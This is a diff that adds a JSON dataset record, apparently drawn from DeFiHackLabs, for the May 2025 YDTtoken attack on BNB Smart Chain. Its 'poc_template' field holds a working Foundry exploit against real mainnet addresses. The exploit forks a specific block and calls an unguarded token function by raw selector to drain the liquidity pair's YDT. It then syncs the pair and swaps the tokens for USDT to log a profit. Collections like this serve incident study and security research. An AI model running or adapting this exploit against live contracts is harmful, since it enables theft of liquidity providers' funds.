@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20250501_ydttoken",
+  "slug": "ydttoken_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "YDTtoken",
+  "attack_date": "2025-05-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "YDTtoken - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\n\nimport \"../interface.sol\";\nimport \"forge-std/Test.sol\";\n\n\npragma solidity ^0.8.13;\n\n\ncontract ContractTest is Test {\n\n    address USDT = 0x55d398326f99059fF775485246999027B3197955;\n    address YDT= 0x3612e4Cb34617bCac849Add27366D8D85C102eFd;\n    address taxmodule =0x013E29791A23020cF0621AeCe8649c38DaAE96f0;\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    address Pair=0xFd13B6E1d07bAd77Dd248780d0c3d30859585242;\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n\n    \n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 50273545);\n    }\n\n    function testExploit() public {\n        uint256 amount=IERC20(YDT).balanceOf(address(Pair));\n\n        address(YDT).call(abi.encodeWithSelector(bytes4(0xec22f4c7),address(Pair),address(this),amount - 1000*1e6,address(taxmodule)));\n\n        address(Pair).call(abi.encodeWithSelector(bytes4(0xfff6cae9)));      \n        address[] memory path = new address[](2);\n        path[0] = address(YDT);\n        path[1] = address(USDT);    \n        IERC20(YDT).approve(address(Router),type(uint256).max);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            IERC20(YDT).balanceOf(address(this)) / 10,\n            0,\n            path,\n            address(this),\n            block.timestamp +200\n        );\n\n\n        emit log_named_decimal_uint(\"Profit in \", IERC20(USDT).balanceOf(address(this)), 18);\n\n    }\n\n    receive() external payable {}\n\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-05/YDTtoken_exp.sol",
+    "is_unlisted": true
+  }
+}
